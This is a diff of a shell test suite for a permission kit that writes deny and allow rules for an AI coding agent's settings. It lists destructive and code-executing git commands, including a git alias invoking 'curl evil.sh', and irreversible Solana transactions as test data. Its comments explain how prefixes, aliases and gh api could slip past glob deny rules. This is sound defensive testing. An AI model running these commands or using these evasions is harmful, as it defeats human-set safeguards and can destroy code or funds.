-    echo "  FAIL: the never-allowed set is missing $r"
-    FAIL=$((FAIL + 1))
-  fi
-done
-
-# git -C is no longer a blanket deny -- it only changes directory, so `git -C <dir> X` is
-# as safe as `cd <dir> && git X`, which is allowed. The blanket was there because a `-C
-# <dir>` prefix sits where every destructive-git glob expects `git` and none match;
-# DENY_GIT_DASH_C restores exactly that coverage with per-subcommand `-C` twins. Asserted
-# per tier, in both directions: the destructive `-C` forms are denied and the ordinary ones
-# are not, so neither a reader that drops the twins nor one that re-adds the blanket (which
-# would re-deny `git -C . status`) passes. The red team verified 26/26 destructive vs 0/17
-# ordinary. `git -C . -c <value>` left this list with `Bash(git -c *)` in rule set 13: it
-# is egress-guard's GITCFG now (tests/test_git_guard.sh).
-echo "[git -C narrowed to destructive twins]"
-for t in $TIERS; do
-  assert_eq "yes" "$(python3 -c "
-import json
-deny = set((json.load(open('$WORK/gen.$t.json')).get('permissions') or {}).get('deny') or [])
-print('yes' if 'Bash(git -C *)' not in deny else 'no')" 2>/dev/null)" \
-    "$t carries no blanket git -C"
-  for cmd in "git -C . clean -fdx" "git -C /tmp/x reset --hard HEAD~3" "git -C . restore ." \
-             "git -C . reflog expire --expire=now --all" "git -C . push --mirror" \
-             "git -C . fetch --upload-pack=/tmp/x.sh ." \
-             "git -C . config --global alias.z !x"; do
-    assert_eq "yes" "$([ "$(python3 "$WORK/gap_probe.py" --deny-matches "$WORK/gen.$t.json" "$cmd" 2>&1)" != none ] && echo yes || echo no)" \
-      "$t denies the destructive \`$cmd\`"
-  done
-  for cmd in "git -C . status --short" "git -C .. log --oneline -8" "git -C /tmp/x diff --stat" \
-             "git -C . rev-parse HEAD" "git -C . branch --show-current" "git -C . fetch origin" \
-             "git -C . commit -m fix" "git -C . branch -D old-branch"; do
-    assert_eq "none" "$(python3 "$WORK/gap_probe.py" --deny-matches "$WORK/gen.$t.json" "$cmd" 2>&1)" \
-      "$t leaves the ordinary \`$cmd\` to run"
-  done
-done
-
-# git -c, rule set 13 (#311). `Bash(git -c *)` is gone at every tier, because a deny beats
-# every allow and hook and no glob can let auditor-skill's `git -c core.fsmonitor=false
-# <subcommand>` through while refusing `-c core.fsmonitor=/tmp/x.sh`; egress-guard's GITCFG
-# refuses every other value (tests/test_git_guard.sh). The rules' half is that the prefix
-# hides no subcommand: every destructive rule has a `git -c *` twin, and every git allow
-# rule a twin behind each of the two safe values and no other. Asserted per tier in all
-# three directions — destructive behind the prefix denied, ordinary behind it allowed, a
-# subcommand the bare form prompts for still prompting, and an unsafe value never allowed.
-echo "[git -c: the safe prefix keeps each subcommand's verdict]"
-for t in $TIERS; do
-  assert_eq "none" "$(python3 -c "
-import json
-deny = set((json.load(open('$WORK/gen.$t.json')).get('permissions') or {}).get('deny') or [])
-print(' '.join(r for r in ('Bash(git -c *)', 'Bash(git -C * -c *)', 'Bash(git -C * -c)') if r in deny) or 'none')" 2>/dev/null)" \
-    "$t carries no blanket git -c deny, which no allow could carve the safe values out of"
-  for cmd in "git -c core.fsmonitor=false clean -fdx" "git -c core.fsmonitor=false clean" \
-             "git -c core.hooksPath=/dev/null reset --hard HEAD~3" "git -c core.fsmonitor=false restore ." \
-             "git -c core.fsmonitor=false checkout -- ." "git -c core.fsmonitor=false reflog expire --expire=now --all" \
-             "git -c core.fsmonitor=false push --mirror origin" "git -c core.fsmonitor=false gc --prune=now" \
-             "git -c core.fsmonitor=false fetch --upload-pack=/tmp/x.sh ." \
-             "git -c core.fsmonitor=false config --global alias.z !x" \
-             "git -c core.fsmonitor=false --config-env=core.pager=X log" \
-             "git -c core.fsmonitor=false --exec-path=/tmp/x ls-remote origin"; do
-    assert_eq "yes" "$([ "$(python3 "$WORK/gap_probe.py" --deny-matches "$WORK/gen.$t.json" "$cmd" 2>&1)" != none ] && echo yes || echo no)" \
-      "$t denies \`$cmd\`, as it denies the subcommand bare"
-  done
-  for cmd in "git -c core.fsmonitor=false status" "git -c core.fsmonitor=false log --oneline -8" \
-             "git -c core.hooksPath=/dev/null diff --stat" "git -c core.fsmonitor=false show HEAD" \
-             "git -c core.hooksPath=/dev/null commit -m fix" "git -c core.fsmonitor=false blame src/lib.rs" \
-             "git -c core.fsmonitor=false commit -m \"tidy: clean up docs\""; do
-    assert_eq "none" "$(python3 "$WORK/gap_probe.py" --deny-matches "$WORK/gen.$t.json" "$cmd" 2>&1)" \
-      "$t leaves \`$cmd\` undenied"
-    assert_eq "yes" "$([ "$(python3 "$WORK/gap_probe.py" --allow-matches "$WORK/gen.$t.json" "$cmd" 2>&1)" != none ] && echo yes || echo no)" \
-      "$t allows \`$cmd\`, as it allows the subcommand bare"
-  done
-  for cmd in "git -c core.fsmonitor=false reset --soft HEAD~1" "git -c core.fsmonitor=false rev-parse HEAD" \
-             "git -c core.fsmonitor=true status" "git -c core.fsmonitor=/tmp/x status" \
-             "git -c core.hooksPath=.git/hooks status" "git -c core.fsmonitor=false -c core.pager=x status" \
-             "git -c core.pager=x status"; do
-    assert_eq "none" "$(python3 "$WORK/gap_probe.py" --allow-matches "$WORK/gen.$t.json" "$cmd" 2>&1)" \
-      "$t pre-approves nothing in \`$cmd\`"
-  done
-done
-# Planted: the one-rule shape an allow twin could have taken would pre-approve a
-# subcommand the bare form prompts for, and the old blanket deny would refuse the safe
-# prefix outright.
-assert_eq "yes" "$(python3 "$WORK/gap_probe.py" --match "git -c core.fsmonitor=false *" \
-  "git -c core.fsmonitor=false reset --soft HEAD~1" 2>&1)" \
-  "planted: Bash(git -c core.fsmonitor=false *) would pre-approve a reset the bare form prompts for"
-assert_eq "yes" "$(python3 "$WORK/gap_probe.py" --match "git -c *" \
-  "git -c core.fsmonitor=false status" 2>&1)" \
-  "planted: the old Bash(git -c *) denies auditor-skill's safe prefix"
-assert_eq "yes" "$(python3 "$WORK/gap_probe.py" --match "git -c * clean *" \
-  "git -c core.fsmonitor=false commit -m \"tidy: clean up docs\"" 2>&1)" \
-  "planted: a gapped Bash(git -c * clean *) twin would deny a commit message naming clean"
-# What the literal-prefix twins cannot see is the hook's (tests/test_git_guard.sh), at
-# every tier: both safe values together, an option between prefix and subcommand.
-for cmd in "git -c core.fsmonitor=false -C . clean -fdx" \
-           "git -c core.fsmonitor=false -c core.hooksPath=/dev/null clean -fdx"; do
-  assert_eq "none" "$(python3 "$WORK/gap_probe.py" --deny-matches "$WORK/gen.off.json" "$cmd" 2>&1)" \
-    "no rule sees \`$cmd\`, which is why the hook decides it ahead of its Off early-exit"
-done
-
-# git --config-env is git -c with the value read from an environment variable, and the
-# reflog's delete and drop take away the same record `reflog expire` does. All three are
-# denied at every tier, like the rules they sit beside. The shape of the --config-env rule
-# is the point worth pinning: its `*` touches the option name, so it may be empty and
-# matches `=` as readily as a space. A ` *` — the shape `git -c *` had — requires the
-# space and leaves the `=` spelling open, which the planted check proves.
-echo "[git --config-env and reflog delete/drop]"
-for t in $TIERS; do
-  MISSING="$(python3 -c "
-import json
-deny = set((json.load(open('$WORK/gen.$t.json')).get('permissions') or {}).get('deny') or [])
-want = ['Bash(git --config-env*)', 'Bash(git reflog delete *)', 'Bash(git reflog drop *)']
-print(' '.join(r for r in want if r not in deny) or 'none')" 2>/dev/null)"
-  assert_eq "none" "$MISSING" "$t denies git --config-env, git reflog delete and git reflog drop"
-done
-for cmd in "git --config-env=core.fsmonitor=X status" "git --config-env core.fsmonitor=X status" \
-           "git --config-env"; do
-  assert_eq "yes" "$(python3 "$WORK/gap_probe.py" --match "git --config-env*" "$cmd" 2>&1)" \
-    "Bash(git --config-env*) matches \`$cmd\`"
-done
-assert_eq "no" "$(python3 "$WORK/gap_probe.py" --match "git --config-env *" \
-  "git --config-env=core.fsmonitor=X status" 2>&1)" \
-  "planted: the spaced shape Bash(git --config-env *) would leave the = spelling open"
-# The on-chain denies hold behind the CLI's global options (#306). solana and spl-token
-# take -u/--url, -k/--keypair, -C/--config and --commitment before the subcommand, and
-# every rule in DENY_IRREVERSIBLE_ONCHAIN is anchored on the literal subcommand, so
-# `solana -um transfer` ran at every tier while `solana transfer` was denied. Each solana
-# and spl-token rule now has a `<bin> -* <rest>` twin. Judged against the whole generated
-# deny set, in both directions: a read behind the same options stays open. Since rule set
-# 15 the group is Medium's and High's: at Off and Relaxed the cluster decides, and only
-# onchain-guard.sh can read it (tests/test_onchain_guard.sh).
-echo "[on-chain denies behind global options]"
-for t in $TIERS; do
-  case $t in off | relaxed) WANT=no ;; *) WANT=yes ;; esac
-  assert_eq "none" "$(python3 -c "
-import json
-deny = set((json.load(open('$WORK/gen.$t.json')).get('permissions') or {}).get('deny') or [])
-print(' '.join(r for r in ('Bash(solana close *)', 'Bash(solana authorize *)') if r in deny) or 'none')" 2>/dev/null)" \
-    "$t no longer carries the dead solana close/authorize rules (no such subcommand)"
-  for cmd in "solana transfer TO 0.5" "solana -um transfer TO 0.5" "solana -u m transfer TO 0.5" \
-             "solana --url https://api.mainnet-beta.solana.com transfer TO 0.5" \
-             "solana --url=mainnet-beta transfer TO 0.5" "solana -k kp.json transfer TO 0.5" \
-             "solana --keypair kp.json --commitment finalized transfer TO 0.5" \
-             "solana -C /tmp/c.yml transfer TO 0.5" "solana -um transfer" \
-             "solana close-vote-account VOTE DEST" "solana -ud close-vote-account VOTE DEST" \
-             "solana authorize-nonce-account NONCE NEW" "solana -um authorize-nonce-account NONCE NEW" \
-             "solana -um withdraw-from-nonce-account NONCE DEST 1" \
-             "spl-token -um burn ACCT 1" "spl-token --url mainnet-beta close --address ACCT" \
-             "solana -um program deploy --final p.so" "solana -um program close PID --bypass-warning" \
-             "solana -um program-v4 finalize PID" "spl-token -um authorize MINT mint --disable" \
-             "solana program deploy --final p.so" "spl-token burn ACCT 1" "anchor deploy --final"; do
-    assert_eq "$WANT" "$([ "$(python3 "$WORK/gap_probe.py" --deny-matches "$WORK/gen.$t.json" "$cmd" 2>&1)" != none ] && echo yes || echo no)" \
-      "$t, a permission rule on \`$cmd\`: $WANT"
-  done
-  for cmd in "solana config set -k other.json" "solana -um config set -k other.json" "solana config set --url devnet --keypair other.json"; do
-    assert_eq "yes" "$([ "$(python3 "$WORK/gap_probe.py" --deny-matches "$WORK/gen.$t.json" "$cmd" 2>&1)" != none ] && echo yes || echo no)" \
-      "$t denies repointing the default signer: \`$cmd\`"
-  done
-  for cmd in "solana -um balance" "solana --url mainnet-beta account ADDR" "solana -um program show PID" \
-             "solana -k kp.json address" "solana -ud stake-account STAKE" "solana -um vote-account VOTE" \
-             "solana --url mainnet-beta transaction-history ADDR" "spl-token -um accounts" \
-             "spl-token --url mainnet-beta balance MINT" "solana -um config get" "solana close --help"; do
-    assert_eq "none" "$(python3 "$WORK/gap_probe.py" --deny-matches "$WORK/gen.$t.json" "$cmd" 2>&1)" \
-      "$t leaves the read \`$cmd\` to run"
-  done
-done
-# Planted: without the twins the option-first spelling is open, which is the hole.
-assert_eq "no" "$(python3 "$WORK/gap_probe.py" --match "solana transfer *" "solana -um transfer TO 0.5" 2>&1)" \
-  "planted: Bash(solana transfer *) alone leaves \`solana -um transfer\` open"
-# The `-*` gap is never empty in a command (a lone `-` is not an option), and gap_probe
-# is taught that rather than the rule set carrying a `solana - transfer` twin. Without the
-# bare twin, though, the trailing ` *` is mandatory and `solana -um transfer` is open.
-plant "an option-first rule without its bare twin" "misses 'solana -ZZZ transfer'" \
-  - "Bash(solana -* transfer)"
-# git --exec-path=<dir> makes git run the helpers and subcommands it finds in dir.
-# Denied at every tier with the `=` in the rule: the bare option only prints the path,
-# and git reads the spaced form the same way, so both stay open.
-echo "[git --exec-path=]"
-for t in $TIERS; do
-  assert_eq "yes" "$(python3 -c "
-import json
-deny = set((json.load(open('$WORK/gen.$t.json')).get('permissions') or {}).get('deny') or [])
-print('yes' if 'Bash(git --exec-path=*)' in deny else 'no')" 2>/dev/null)" "$t denies git --exec-path="
-  assert_eq "none" "$(python3 "$WORK/gap_probe.py" --deny-matches "$WORK/gen.$t.json" "git --exec-path" 2>&1)" \
-    "$t leaves the bare \`git --exec-path\` open (it prints the path)"
-done
-for cmd in "git --exec-path=/tmp/x ls-remote origin" "git --exec-path=/tmp/x"; do
-  assert_eq "yes" "$(python3 "$WORK/gap_probe.py" --match "git --exec-path=*" "$cmd" 2>&1)" \
-    "Bash(git --exec-path=*) matches \`$cmd\`"
-done
-for verb in "git reflog delete" "git reflog drop"; do
-  assert_eq "yes" "$(python3 "$WORK/gap_probe.py" --match "$verb *" "$verb" 2>&1)" \
-    "Bash($verb *) denies a bare \`$verb\` by itself, so it needs no twin"
-done
-assert_eq "yes" "$(python3 "$WORK/gap_probe.py" --match "git reflog delete *" \
-  "git reflog delete --rewrite --updateref HEAD@{1}" 2>&1)" "Bash(git reflog delete *) matches its flagged form"
-assert_eq "yes" "$(python3 "$WORK/gap_probe.py" --match "git reflog drop *" \
-  "git reflog drop --all --single-worktree" 2>&1)" "Bash(git reflog drop *) matches its flagged form"
-# The reads beside them stay open at every tier, judged against the whole generated deny
-# set rather than the two new rules, so a broader rule added later is caught here too.
-for t in $TIERS; do
-  for cmd in "git reflog" "git reflog show" "git reflog show --date=iso HEAD" "git reflog list" \
-             "git reflog exists refs/heads/main"; do
-    assert_eq "none" "$(python3 "$WORK/gap_probe.py" --deny-matches "$WORK/gen.$t.json" "$cmd" 2>&1)" \
-      "$t leaves \`$cmd\` open (a read)"
-  done
-done
-python3 - "$WORK/gen.relaxed.json" "$WORK/planted-reflog.json" <<'PY'
-import json, sys
-s = json.load(open(sys.argv[1]))
-s["permissions"]["deny"].append("Bash(git reflog *)")
-json.dump(s, open(sys.argv[2], "w"))
-PY
-assert_eq "Bash(git reflog *)" "$(python3 "$WORK/gap_probe.py" --deny-matches "$WORK/planted-reflog.json" "git reflog show" 2>&1)" \
-  "planted: a whole-subcommand Bash(git reflog *) would close the reads, and the check names it"
 
 # High fences .git/config and .git/hooks/ from the file tools. Claude Code's sandbox
 # already refuses shell writes there at every tier that runs it, so the gap was the
@@ -1321,16 +749,6 @@ deny = (json.load(open(sys.argv[1])).get('permissions') or {}).get('deny') or []
 print(' '.join(r for r in deny if '.git/' in r and r.startswith('Edit(')) or 'none')" "$WORK/wt.$t.json" 2>/dev/null)" \
         "worktree '$WT_LABEL' at $t: no .git Edit rule (High only, even in a worktree)"
     done
-    # Below High the common dir stays shell-writable on purpose: shippability gate 4
-    # keeps a first-time `git submodule update --init` working in a linked worktree, and
-    # that writes submodule.<name>.url into the common config.
-    for t in relaxed medium; do
-      assert_eq "none" "$(python3 -c "
-import json, sys
-dw = ((json.load(open(sys.argv[1])).get('sandbox') or {}).get('filesystem') or {}).get('denyWrite') or []
-print(' '.join(p for p in dw if p.startswith(sys.argv[2])) or 'none')" "$WORK/wt.$t.json" "$COMMON" 2>/dev/null)" \
-        "worktree '$WT_LABEL' at $t: no shell fence on the common dir, so submodule init keeps working"
-    done
   done
   # Planted: the same High file with its absolute rules taken out, which is what the
   # project-relative rules alone would leave — the common dir's config writable.
@@ -1344,61 +762,54 @@ PY
   assert_contains "$(python3 "$WORK/edit_deny.py" "$WORK/planted-wt.json" denied "$COMMON/config" 2>&1)" \
     "$COMMON/config" "planted: without the absolute rules a worktree's common config is writable, and the check says so"
 
-  # #165: in a linked worktree of the KIT's repository the same absolute path would land
-  # in the settings.json every install copies. Refused there for every user tier, dry
-  # run aside; maintainer is local-only and still applies. A user project's worktree is
-  # unaffected (above): it needs the path, and on any other machine the path is inert.
+
+  # #165: in a linked worktree of the KIT's repository, High's absolute path would land in
+  # the settings.json every install copies. High is refused there, dry run aside; the
+  # other tiers emit no machine path since rule set 17 and apply, maintainer included.
   for wt in "$WT_SIB" "$WT_MAIN/.claude/worktrees/inner"; do
     WT_LABEL="$(basename "$wt")"
     cp "$REPO_ROOT/.claude/settings.json" "$SECURITY" "$wt/.claude/"
     touch "$wt/CLAUDE-solana.md" "$wt/install.sh"
     cp "$wt/.claude/settings.json" "$WORK/wt-kit-before.json"
     cp "$wt/.claude/security.json" "$WORK/wt-kit-before-sec.json"
-    for t in relaxed high; do
-      set +e
-      WT_OUT="$( (cd "$wt" && CLAUDE_PROJECT_DIR="$wt" bash .claude/bin/firewall.sh apply "$t") 2>&1 )"; WT_RC=$?
-      set -e
-      TOTAL=$((TOTAL + 1))
-      if [ "$WT_RC" -ne 0 ] && printf '%s' "$WT_OUT" | grep -q "refusing to write" \
-         && cmp -s "$WORK/wt-kit-before.json" "$wt/.claude/settings.json" \
-         && cmp -s "$WORK/wt-kit-before-sec.json" "$wt/.claude/security.json"; then
-        echo "  PASS: kit worktree '$WT_LABEL' at $t: apply refused, both files untouched"
-        PASS=$((PASS + 1))
-      else
-        echo "  FAIL: kit worktree '$WT_LABEL' at $t: apply not refused (exit $WT_RC): $(printf '%s' "$WT_OUT" | head -2)"
-        FAIL=$((FAIL + 1))
-      fi
-    done
     set +e
-    WT_OUT="$( (cd "$wt" && CLAUDE_PROJECT_DIR="$wt" bash .claude/bin/firewall.sh apply relaxed --dry-run) 2>&1 )"; WT_RC=$?
+    WT_OUT="$( (cd "$wt" && CLAUDE_PROJECT_DIR="$wt" bash .claude/bin/firewall.sh apply high) 2>&1 )"; WT_RC=$?
     set -e
-    assert_eq "1" "$WT_RC" "kit worktree '$WT_LABEL': --dry-run exits 1, as the refused apply would"
+    TOTAL=$((TOTAL + 1))
+    if [ "$WT_RC" -ne 0 ] && printf '%s' "$WT_OUT" | grep -q "refusing to write" \
+       && cmp -s "$WORK/wt-kit-before.json" "$wt/.claude/settings.json" \
+       && cmp -s "$WORK/wt-kit-before-sec.json" "$wt/.claude/security.json"; then
+      echo "  PASS: kit worktree '$WT_LABEL' at high: apply refused, both files untouched"
+      PASS=$((PASS + 1))
+    else
+      echo "  FAIL: kit worktree '$WT_LABEL' at high: apply not refused (exit $WT_RC): $(printf '%s' "$WT_OUT" | head -2)"
+      FAIL=$((FAIL + 1))
+    fi
+    set +e
+    WT_OUT="$( (cd "$wt" && CLAUDE_PROJECT_DIR="$wt" bash .claude/bin/firewall.sh apply high --dry-run) 2>&1 )"; WT_RC=$?
+    set -e
+    assert_eq "1" "$WT_RC" "kit worktree '$WT_LABEL': --dry-run at high exits 1, as the refused apply would"
     assert_contains "$WT_OUT" "WARNING: a real apply would be refused" "kit worktree '$WT_LABEL': --dry-run says a real apply would be refused"
-    assert_contains "$WT_OUT" "were not written" "kit worktree '$WT_LABEL': --dry-run still reports the whole plan"
-    assert_eq "same" "$(cmp -s "$WORK/wt-kit-before.json" "$wt/.claude/settings.json" && echo same || echo changed)" \
-      "kit worktree '$WT_LABEL': --dry-run left settings.json untouched"
-    set +e
-    (cd "$wt" && CLAUDE_PROJECT_DIR="$wt" bash .claude/bin/firewall.sh apply maintainer) > "$WORK/wt-apply.log" 2>&1; WT_RC=$?
-    set -e
-    assert_eq "0" "$WT_RC" "kit worktree '$WT_LABEL': maintainer, the local-only tier, still applies"
-    assert_file_contains "$wt/.claude/settings.json" "$COMMON" \
-      "kit worktree '$WT_LABEL': maintainer grants the common dir, so git keeps working there"
+    for t in relaxed maintainer; do
+      set +e
+      (cd "$wt" && CLAUDE_PROJECT_DIR="$wt" bash .claude/bin/firewall.sh apply "$t") > "$WORK/wt-apply.log" 2>&1; WT_RC=$?
+      set -e
+      assert_eq "0" "$WT_RC" "kit worktree '$WT_LABEL': $t applies"
+      assert_eq "no" "$(grep -qF "$COMMON" "$wt/.claude/settings.json" && echo yes || echo no)" \
+        "kit worktree '$WT_LABEL': $t writes no machine path"
+    done
     rm -f "$wt/CLAUDE-solana.md" "$wt/install.sh"
   done
 fi
 
 # The kit installed in a monorepo's subfolder: the parent repository's .git is the common
-# dir, outside the project, so git_common_write() grants it to the shell. High denies its
-# config and hooks/ by absolute path, and that Edit deny reaches the sandbox as a write
-# deny too. Below High nothing does, deliberately, as for a linked worktree above, and
-# neither does the maintainer tier, built from Relaxed's plan (asserted below). A plain
-# repository gets no absolute .git entry at any tier: its .git is inside the project.
+# dir, outside the project. High denies its config and hooks/ by absolute path; no other
+# tier does. A plain repository gets no absolute .git entry at any tier.
 echo "[a monorepo parent's .git, and a plain repository]"
 MONO="$WORK/mono"
 if git init -q "$MONO" > "$WORK/mono.log" 2>&1 && mkdir -p "$MONO/app/.claude/bin" && git init -q "$WORK/plainrepo" >> "$WORK/mono.log" 2>&1 \
    && mkdir -p "$WORK/plainrepo/.claude/bin"; then
   MCOMMON="$(python3 -c "import os, sys; print(os.path.realpath(sys.argv[1]))" "$MONO/.git")"
-  PCOMMON="$(python3 -c "import os, sys; print(os.path.realpath(sys.argv[1]))" "$WORK/plainrepo/.git")"
   for d in "$MONO/app" "$WORK/plainrepo"; do
     cp "$REPO_ROOT/.claude/settings.json" "$SECURITY" "$d/.claude/"
     cp "$FIREWALL" "$d/.claude/bin/firewall.sh"
@@ -1411,208 +822,22 @@ if git init -q "$MONO" > "$WORK/mono.log" 2>&1 && mkdir -p "$MONO/app/.claude/bi
   done
   assert_eq "none" "$(python3 "$WORK/edit_deny.py" "$WORK/mono.high.json" denied \
     "$MCOMMON/config" "$MCOMMON/hooks" "$MCOMMON/hooks/pre-commit" 2>&1)" \
-    "monorepo at high: the parent's .git config and hooks are denied by absolute path"
+    "monorepo subfolder at high: the parent's .git/config and hooks are denied by absolute path"
   for t in off relaxed medium; do
-    assert_eq "none" "$(python3 -c "
-import json, sys
-s = json.load(open(sys.argv[1]))
-deny = (s.get('permissions') or {}).get('deny') or []
-dw = ((s.get('sandbox') or {}).get('filesystem') or {}).get('denyWrite') or []
-print(' '.join([r for r in deny if sys.argv[2] in r] + [p for p in dw if p.startswith(sys.argv[2])]) or 'none')" "$WORK/mono.$t.json" "$MCOMMON" 2>/dev/null)" \
-      "monorepo at $t: no fence on the parent's .git (submodule init keeps working)"
+    assert_eq "no" "$(grep -qF "$MCOMMON" "$WORK/mono.$t.json" && echo yes || echo no)" \
+      "monorepo subfolder at $t: no absolute .git rule"
   done
-  # The maintainer tier is built from Relaxed's plan, so at rule set 9 it inherits both
-  # halves: no fence on an out-of-project common dir (a kit maintainer's linked worktree
-  # is that case, and the tier exists so `git submodule update --init` works there), and
-  # the --exec-path= deny, which is not one of its four omissions.
-  touch "$MONO/app/CLAUDE-solana.md" "$MONO/app/install.sh"
-  (cd "$MONO/app" && CLAUDE_PROJECT_DIR="$MONO/app" bash .claude/bin/firewall.sh apply maintainer) > "$WORK/mono-maintainer-apply.log" 2>&1 || true
-  FAIL_BEFORE=$FAIL
-  assert_eq "maintainer none yes" "$(python3 -c "
-import json, sys
-s = json.load(open(sys.argv[1]))
-deny = (s.get('permissions') or {}).get('deny') or []
-dw = ((s.get('sandbox') or {}).get('filesystem') or {}).get('denyWrite') or []
-fence = [r for r in deny if sys.argv[2] in r] + [p for p in dw if p.startswith(sys.argv[2])]
-e = json.load(open(sys.argv[3])).get('enforced') or {}
-tier = 'maintainer' if e.get('maintainer') is True else e.get('tier')
-print(tier, ' '.join(fence) or 'none', 'yes' if 'Bash(git --exec-path=*)' in deny else 'no')" "$MONO/app/.claude/settings.json" "$MCOMMON" "$MONO/app/.claude/security.json" 2>/dev/null)" \
-    "monorepo at maintainer: no fence on the parent's .git, and git --exec-path= is denied"
-  if [ "$FAIL" -ne "$FAIL_BEFORE" ]; then
-    echo "    maintainer apply output (tail):"; tail -5 "$WORK/mono-maintainer-apply.log" | sed 's/^/      /'
-  fi
-  rm -f "$MONO/app/CLAUDE-solana.md" "$MONO/app/install.sh"
   for t in off relaxed medium high; do
     assert_eq "none" "$(python3 -c "
 import json, sys
-print(' '.join(x for x in [json.dumps(json.load(open(sys.argv[1])))] if sys.argv[2] in x) and 'absolute .git path' or 'none')" "$WORK/plainrepo.$t.json" "$PCOMMON" 2>/dev/null)" \
-      "plain repository at $t: no absolute .git path anywhere in the generated file"
+deny = (json.load(open(sys.argv[1])).get('permissions') or {}).get('deny') or []
+print(' '.join(r for r in deny if r.startswith('Edit(//')) or 'none')" "$WORK/plainrepo.$t.json" 2>/dev/null)" \
+      "plain repository at $t: no absolute .git rule"
   done
 else
-  TOTAL=$((TOTAL + 1)); FAIL=$((FAIL + 1))
   echo "  FAIL: could not build the monorepo fixture: $(tail -3 "$WORK/mono.log")"
+  TOTAL=$((TOTAL + 1)); FAIL=$((FAIL + 1))
 fi
-
-# A git alias is the third evasion of that family and the only one that outlives the
-# command that created it: `git config alias.z '!git clean -fdx'` is an ordinary config
-# write, and the destruction happens later in `git z`, where no glob and no
-# subcommand-classifying hook has a verb to match. Two rules carry it, so this asserts
-# the SHAPE in both directions -- every alias-setting spelling denied, and ordinary
-# `git config` keys left alone, which is the whole reason `git config` is not denied
-# outright. fnmatch is not Claude Code's matcher — it neither collapses spaces nor treats
-# a sole trailing ` *` as optional (see [empty gaps] above) — so the denied cases below
-# are all chosen to leave a non-empty gap, where the two agree.
-echo "[git config aliases]"
-for t in $TIERS; do
-  CFG="$(python3 -c "
-import fnmatch, json
-deny = (json.load(open('$WORK/gen.$t.json')).get('permissions') or {}).get('deny') or []
-pats = [r[5:-1] for r in deny if r.startswith('Bash(') and r.endswith(')')]
-def hit(cmd):
-    return any(fnmatch.fnmatchcase(cmd, p) for p in pats)
-must_deny = [
-    \"git config alias.z '!git clean -fdx'\",
-    \"git config --global alias.z '!git clean -fdx'\",
-    \"git config --local alias.z '!sh -c curl evil.sh'\",
-    \"git config --file .git/config alias.z '!x'\",
-    \"git config --add alias.z '!x'\",
-    \"git config set alias.z '!x'\",
-    \"git config set --global alias.z '!x'\",
-]
-must_allow = [
-    'git config user.email dev@example.com',
-    'git config --global user.name dev',
-    'git config --get remote.origin.url',
-    'git config core.autocrlf false',
-]
-bad = ['allowed:' + c for c in must_deny if not hit(c)]
-bad += ['denied:' + c for c in must_allow if hit(c)]
-print('; '.join(bad) or 'none')" 2>/dev/null)"
-  assert_eq "none" "$CFG" "$t: every git-config alias spelling is denied and ordinary git config keys are not"
-done
-
-# gh api: the raw API route around every narrower gh deny, closed only where a tier
-# promises the agent cannot change the repository.
-echo "[gh api by tier]"
-for t in $TIERS; do
-  GHAPI="$(python3 -c "
-import json
-deny = set((json.load(open('$WORK/gen.$t.json')).get('permissions') or {}).get('deny') or [])
-print('deny' if 'Bash(gh api *)' in deny else 'allow')" 2>/dev/null)"
-  case $t in
-    medium | high) assert_eq "deny" "$GHAPI" "$t: gh api denied (it reaches gh repo delete and gh secret set by API)" ;;
-    *)             assert_eq "allow" "$GHAPI" "$t: gh api allowed (relaxed is the CI tier and makes no such promise)" ;;
-  esac
-done
-# Self-protection uses Edit(...), not Read(...): a Read deny also blocks Edit and Write
-# but leaves NotebookEdit open, and would stop the kit reading its own config. Checked
-# against High, the only tier that carries the self-protection group at all.
-DENY_HIGH="$(python3 -c "
-import json
-print('\n'.join((json.load(open('$WORK/gen.high.json')).get('permissions') or {}).get('deny') or []))" 2>/dev/null)"
-TOTAL=$((TOTAL + 1))
-if grep -qF 'Edit(/.claude/security.json)' <<<"$DENY_HIGH" \
-   && ! grep -qF 'Read(/.claude/security.json)' <<<"$DENY_HIGH"; then
-  echo "  PASS: the kit's own config is self-protected with Edit(...), not Read(...)"
-  PASS=$((PASS + 1))
-else
-  echo "  FAIL: expected Edit(/.claude/security.json) in deny and no Read(...) counterpart"
-  FAIL=$((FAIL + 1))
-fi
-
-# ── the Solana config dir is never read-denied as a directory ───────────────
-# Read denies project into sandbox.denyRead and the sandbox covers Bash *and children*,
-# so a dir-wide deny leaves solana/anchor unable to resolve a signer at all ("Unable to
-# read keypair file"). anchor init points Anchor.toml at that dir by default.
-echo "[solana config dir]"
-for t in $TIERS; do
-  DIRWIDE="$(python3 -c "
-import json
-fs = ((json.load(open('$WORK/gen.$t.json')).get('sandbox') or {}).get('filesystem') or {})
-base = '~/.config/solana'
-bad = [e for e in (fs.get('denyRead') or [])
-       if e.rstrip('/') == base or e in (base + '/**', base + '/*', base + '/')]
-print(' '.join(bad) or 'none')" 2>/dev/null)"
-  assert_eq "none" "$DIRWIDE" "$t: the Solana config directory itself is not in sandbox denyRead"
-done
-# Medium and High still deny the keypairs under it, and leave cli/config.yml readable
-# so `solana config get` keeps working.
-MED_JSON_DENY="$(python3 -c "
-import json
-fs = ((json.load(open('$WORK/gen.medium.json')).get('sandbox') or {}).get('filesystem') or {})
-ent = [e for e in (fs.get('denyRead') or []) if e.startswith('~/.config/solana') and e.endswith('.json')]
-print(' '.join(ent) or 'none')" 2>/dev/null)"
-TOTAL=$((TOTAL + 1))
-if [ "$MED_JSON_DENY" != "none" ]; then
-  echo "  PASS: medium denies *.json under the Solana config dir ($MED_JSON_DENY)"
-  PASS=$((PASS + 1))
-else
-  echo "  FAIL: medium denies nothing under the Solana config dir"
-  FAIL=$((FAIL + 1))
-fi
-for t in medium high; do
-  assert_eq "none" "$(python3 -c "
-import json
-fs = ((json.load(open('$WORK/gen.$t.json')).get('sandbox') or {}).get('filesystem') or {})
-print(' '.join(e for e in (fs.get('denyRead') or []) if 'cli/config.yml' in e) or 'none')" 2>/dev/null)" \
-    "$t leaves the Solana cli/config.yml readable (solana config get keeps working)"
-done
-
-# ── shippability carve-outs: toolchain roots, temp root, git common dir ─────
-# Each of these broke a default install: cargo needs write to its registry cache,
-# `mktemp -d` is in update.sh's frozen byte range, and a linked worktree's gitdir sits
-# outside the working dir so submodule init needs it.
-echo "[carve-outs]"
-for t in $TIERS; do
-  MISSING="$(python3 -c "
-import json
-d = json.load(open('$WORK/gen.$t.json'))
-sb = d.get('sandbox') or {}
-fs = sb.get('filesystem') or {}
-denies = (fs.get('denyWrite') or []) + (fs.get('denyRead') or [])
-if not sb.get('enabled') and not denies:
-    print('none'); raise SystemExit      # nothing to carve out of
